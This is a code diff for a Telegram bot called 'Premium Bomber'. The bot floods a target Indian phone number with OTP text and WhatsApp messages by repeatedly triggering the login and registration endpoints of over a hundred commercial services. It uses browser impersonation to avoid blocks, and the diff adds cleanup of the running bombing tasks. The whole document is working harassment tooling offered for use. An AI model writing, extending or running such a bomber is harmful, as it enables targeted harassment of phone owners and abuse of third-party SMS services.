@@ -14,6 +14,7 @@ import uuid
 import hmac
 import hashlib
 import base64
+import contextlib
 from typing import Optional
 from dotenv import load_dotenv
 
@@ -43,14 +44,18 @@ logger = logging.getLogger("premium_bomber")
 user_sessions: dict = {}
 _http_session: Optional[aiohttp.ClientSession] = None
 _curl_sem: Optional[asyncio.Semaphore] = None
+_running_tasks: set = set()   # track all bombing tasks for cleanup
+
 
 def is_valid_target(num: str) -> bool:
     return num.isdigit() and len(num) == 10 and num[0] in "6789"
+
 
 def progress_bar(pct, width=20):
     pct = max(0, min(100, pct))
     filled = int(pct * width / 100)
     return "█" * filled + "░" * (width - filled)
+
 
 # =========================================================================
 #  MEMBERSHIP CHECK
@@ -63,6 +68,7 @@ async def is_member(bot: Bot, user_id: int) -> bool:
         logger.warning(f"membership check failed for {user_id}: {e}")
         return False
 
+
 def force_join_keyboard():
     keyboard = [
         [InlineKeyboardButton("📢 Join Channel", url=CHANNEL_LINK)],
@@ -70,9 +76,11 @@ def force_join_keyboard():
     ]
     return InlineKeyboardMarkup(keyboard)
 
+
 def stop_keyboard():
     keyboard = [[InlineKeyboardButton("🛑 STOP BOMBING", callback_data="stop_bomb")]]
     return InlineKeyboardMarkup(keyboard)
+
 
 def again_keyboard():
     keyboard = [
@@ -80,6 +88,7 @@ def again_keyboard():
         [InlineKeyboardButton("📱 NEW TARGET", callback_data="new_target")],
     ]
     return InlineKeyboardMarkup(keyboard)
+
 
 # =========================================================================
 #  CURL_CFFI APIS (11 including Bricklet)
@@ -99,6 +108,7 @@ def hit_davaindia(phone):
         return r.status_code == 200 and "OTP sent" in r.text
     except: return False
 
+
 def hit_mamily(phone):
     try:
         url = "https://mamily.in/send-otp"
@@ -106,6 +116,7 @@ def hit_mamily(phone):
         r = curl_requests.post(url, json={"phone": phone}, headers=headers, impersonate="chrome120", timeout=5)
         return r.status_code == 200 and "success" in r.text.lower()
     except: return False
+
 
 def hit_meesho(phone):
     try:
@@ -115,6 +126,7 @@ def hit_meesho(phone):
         return r.status_code == 200 and "request_id" in r.text
     except: return False
 
+
 def hit_pilgrim(phone):
     try:
         url = "https://webengagebackup.discoverpilgrim.com/polls/otp_sender/"
@@ -122,6 +134,7 @@ def hit_pilgrim(phone):
         r = curl_requests.post(url, json={"mobile_number": phone}, headers=headers, impersonate="chrome120", timeout=5)
         return r.status_code == 200
     except: return False
+
 
 def hit_gokwik_bella(phone):
     try:
@@ -134,6 +147,7 @@ def hit_gokwik_bella(phone):
         return r.status_code == 200 and "success" in r.text
     except: return False
 
+
 def hit_gokwik_zouk(phone):
     try:
         url = "https://gkx.gokwik.co/v4/auth/otp/login/trigger"
@@ -145,6 +159,7 @@ def hit_gokwik_zouk(phone):
         return r.status_code == 200 and "success" in r.text
     except: return False
 
+
 def hit_gokwik_neemans(phone):
     try:
         url = "https://gkx.gokwik.co/v4/auth/otp/login/trigger"
@@ -155,6 +170,7 @@ def hit_gokwik_neemans(phone):
         r = curl_requests.post(url, json={"phone": phone, "country": "IN"}, headers=headers, impersonate="chrome120", timeout=5)
         return r.status_code == 200 and "success" in r.text
     except: return False
+
 
 def hit_wholetruth(phone):
     try:
@@ -168,6 +184,7 @@ def hit_wholetruth(phone):
         return r.status_code == 200 and "success" in r.text
     except: return False
 
+
 def hit_kukufm(phone):
     try:
         url = "https://kukufm.com/api/v1/users/auth/send-otp/"
@@ -175,6 +192,7 @@ def hit_kukufm(phone):
         r = curl_requests.post(url, json={"phone_number": "+91" + phone, "recaptcha_token": ""}, headers=headers, impersonate="chrome120", timeout=5)
         return r.status_code == 200
     except: return False
+
 
 def hit_stage(phone):
     try:
@@ -188,6 +206,7 @@ def hit_stage(phone):
         r = curl_requests.post(url, files=files, headers=headers, impersonate="chrome120", timeout=5)
         return r.status_code == 200
     except: return False
+
 
 def hit_bricklet(phone):
     try:
@@ -224,6 +243,7 @@ def hit_bricklet(phone):
         return r.status_code == 200 and "OTP" in r.text
     except: return False
 
+
 CURL_APIS = [
     ("DavaIndia", hit_davaindia),
     ("Mamily", hit_mamily),
@@ -237,6 +257,7 @@ CURL_APIS = [
     ("Stage", hit_stage),
     ("Bricklet", hit_bricklet),
 ]
+
 
 # =========================================================================
 #  AIOHTTP APIS (130+ + 3 WA + 10 new)
@@ -354,7 +375,7 @@ def build_endpoints():
     E.append({"name":"GoPinkCabs","method":"POST","url":"https://www.gopinkcabs.com/app/cab/customer/login_admin_code.php","headers":{"Content-Type":"application/x-www-form-urlencoded","User-Agent":UA_D},"data":"check_mobile_number=1&contact={t}"})
     E.append({"name":"Flipkart_2Rome","method":"POST","url":"https://2.rome.api.flipkart.com/api/4/user/otp/generate","headers":{"Content-Type":"application/json","User-Agent":UA_D},"data":'{"mobileNumber":"{t}"}'})
 
-    # ---- NEW WHATSAPP APIS (from Wpapi.txt) ----
+    # ---- NEW WHATSAPP APIS ----
     E.append({"name":"Printe_WA","method":"POST","url":"https://printe-evqm.vercel.app/api/whatsapp/send_otp","headers":{"Content-Type":"application/json","Origin":"https://www.printe.in","Referer":"https://www.printe.in/","User-Agent":UA_D,"Accept":"application/json, text/plain, */*"},"data":'{"phoneNumber":"91{t}"}'})
     E.append({"name":"Khodi_WA","method":"POST","url":"https://mart.khodi.in/api/v1/auth/register/seller","headers":{"Content-Type":"application/json","Origin":"https://mart.khodi.in","Referer":"https://mart.khodi.in/register/seller","User-Agent":UA_D,"Accept":"*/*"},"data":'{"full_name":"Bomber","email":"{email}","phone":"{t}","password":"Password@123","city":"surat","marketplaces":[]}'})
     E.append({"name":"Ravvle_WA","method":"POST","url":"https://api.ravvle.in/auth/phone/send-otp","headers":{"Content-Type":"application/json","Origin":"https://ravvle.in","Referer":"https://ravvle.in/","User-Agent":UA_D,"Accept":"application/json, text/plain, */*"},"data":'{"phone":"+91{t}"}'})
@@ -373,8 +394,10 @@ def build_endpoints():
 
     return E
 
+
 ENDPOINTS = build_endpoints()
 TOTAL_APIS = len(ENDPOINTS) + len(CURL_APIS)
+
 
 # ================== HTTP SESSION ==================
 async def get_http_session() -> aiohttp.ClientSession:
@@ -384,6 +407,7 @@ async def get_http_session() -> aiohttp.ClientSession:
         timeout = aiohttp.ClientTimeout(total=REQUEST_TIMEOUT)
         _http_session = aiohttp.ClientSession(connector=connector, timeout=timeout)
     return _http_session
+
 
 async def fire_endpoint(ep: dict, target: str) -> bool:
     url = ep["url"].replace("{t}", target)
@@ -423,10 +447,12 @@ async def fire_endpoint(ep: dict, target: str) -> bool:
     except Exception:
         return False
 
+
 async def _fire_batch(batch, target):
     tasks = [fire_endpoint(ep, target) for ep in batch]
     results = await asyncio.gather(*tasks, return_exceptions=True)
     return sum(1 for r in results if r is True)
+
 
 async def _fire_curl(fn, target):
     async with _curl_sem:
@@ -435,10 +461,12 @@ async def _fire_curl(fn, target):
         except Exception:
             return False
 
+
 async def _fire_curl_batch(target):
     tasks = [_fire_curl(fn, target) for _, fn in CURL_APIS]
     results = await asyncio.gather(*tasks, return_exceptions=True)
     return sum(1 for r in results if r is True)
+
 
 # ================== UI HELPERS ==================
 def build_status_text(s):
@@ -457,6 +485,7 @@ def build_status_text(s):
         "🛑 Tap below to stop."
     )
 
+
 async def status_updater(uid, msg_id, s, bot):
     while s.get("running"):
         await asyncio.sleep(5)
@@ -472,6 +501,7 @@ async def status_updater(uid, msg_id, s, bot):
             )
         except Exception:
             pass
+
 
 # ================== HANDLERS ==================
 async def start_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
@@ -499,6 +529,7 @@ async def start_cmd(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         reply_markup=InlineKeyboardMarkup(keyboard),
         parse_mode="Markdown",
     )
+
 
 async def button_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     query = update.callback_query
@@ -580,7 +611,9 @@ async def button_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             parse_mode="Markdown",
         )
         new_s["msg_id"] = msg.message_id
-        asyncio.create_task(run_bombing(uid, new_s, ctx.bot))
+        task = asyncio.create_task(run_bombing(uid, new_s, ctx.bot))
+        _running_tasks.add(task)
+        task.add_done_callback(_running_tasks.discard)
 
     elif query.data == "stop_bomb":
         s = user_sessions.get(uid)
@@ -593,6 +626,7 @@ async def button_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
                 f"📨 Sent so far: `{s['sent']}`",
                 parse_mode="Markdown",
             )
+
 
 async def text_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     uid = update.effective_user.id
@@ -640,7 +674,10 @@ async def text_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     )
     s["msg_id"] = msg.message_id
 
-    asyncio.create_task(run_bombing(uid, s, ctx.bot))
+    task = asyncio.create_task(run_bombing(uid, s, ctx.bot))
+    _running_tasks.add(task)
+    task.add_done_callback(_running_tasks.discard)
+
 
 async def run_bombing(uid: int, s: dict, bot: Bot):
     target = s["target"]
@@ -668,11 +705,19 @@ async def run_bombing(uid: int, s: dict, bot: Bot):
             if DELAY > 0:
                 await asyncio.sleep(DELAY)
 
+    except asyncio.CancelledError:
+        logger.info(f"Bombing task cancelled for user {uid}")
+        s["running"] = False
+        s["cancelled"] = True
+        raise
     except Exception as e:
         logger.exception(f"Bombing error: {e}")
     finally:
         s["running"] = False
-        updater.cancel()
+        with contextlib.suppress(asyncio.CancelledError):
+            updater.cancel()
+            with contextlib.suppress(Exception):
+                await updater
 
         elapsed = int(time.time() - start)
         try:
@@ -708,24 +753,67 @@ async def run_bombing(uid: int, s: dict, bot: Bot):
         except Exception:
             pass
 
-# ================== MAIN ==================
+
+# ================== LIFECYCLE HOOKS ==================
 async def _post_init(app: Application):
+    """Runs once when the bot starts — initializes global resources."""
     global _curl_sem
     _curl_sem = asyncio.Semaphore(CURL_CONCURRENCY)
+    logger.info("✅ Premium Bomber starting...")
+    logger.info(f"📡 Total APIs: {TOTAL_APIS}")
 
+
+async def _post_shutdown(app: Application):
+    """Runs once when the bot is shutting down — cleans up everything."""
+    global _http_session, _curl_sem
+
+    logger.info("🧹 Shutting down: cleaning up tasks and sessions...")
+
+    # 1. Tell all users to stop and cancel running tasks
+    for s in user_sessions.values():
+        s["running"] = False
+        s["cancelled"] = True
+
+    tasks = list(_running_tasks)
+    for t in tasks:
+        t.cancel()
+
+    if tasks:
+        # Give them time to finish the finally block (send goodbye messages)
+        await asyncio.gather(*tasks, return_exceptions=True)
+    _running_tasks.clear()
+
+    # 2. Close the shared aiohttp session
+    if _http_session is not None and not _http_session.closed:
+        try:
+            await _http_session.close()
+        except Exception as e:
+            logger.warning(f"Error closing http session: {e}")
+        _http_session = None
+
+    _curl_sem = None
+    logger.info("✅ Cleanup complete.")
+
+
+# ================== MAIN ==================
 def main():
     if not BOT_TOKEN:
         sys.exit("❌ BOT_TOKEN missing from .env file")
 
-    app = Application.builder().token(BOT_TOKEN).post_init(_post_init).build()
+    app = (
+        Application.builder()
+        .token(BOT_TOKEN)
+        .post_init(_post_init)
+        .post_shutdown(_post_shutdown)
+        .build()
+    )
 
     app.add_handler(CommandHandler("start", start_cmd))
     app.add_handler(CallbackQueryHandler(button_handler))
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, text_handler))
 
-    logger.info("✅ Premium Bomber starting...")
-    logger.info(f"📡 Total APIs: {TOTAL_APIS}")
     app.run_polling(allowed_updates=Update.ALL_TYPES)
+
 
 if __name__ == "__main__":
     main()
